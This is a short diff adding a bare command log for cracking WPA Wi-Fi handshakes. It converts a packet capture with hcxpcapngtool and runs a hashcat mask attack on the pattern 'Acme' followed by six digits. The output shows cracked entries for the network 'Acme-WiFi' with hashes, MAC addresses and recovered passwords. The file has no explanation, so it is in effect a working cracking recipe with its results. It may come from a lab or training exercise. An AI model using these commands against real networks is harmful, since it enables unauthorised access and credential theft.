@@ -1,0 +1,8 @@
+hcxpcapngtool -o ./1/output.22000 ./1/capture-1.pcap
+
+hashcat -m 22000 -a 3 output.22000 Acme?d?d?d?d?d?d
+
+hashcat -m 22000 output.22000 --show
+5c60e0bd037f0803e67d6be342cb20e1:001a1e52b744:3c22fb500085:Acme-WiFi:Acme856402
+c55c4e7663e0885dbcf5cc5dff9ea9f7:001a1e52b744:8c859049f8a2:Acme-WiFi:Acme856402
+05dc85114eb78521c033e4b15ad69252:001a1e52b744:f01898891b40:Acme-WiFi:Acme362865
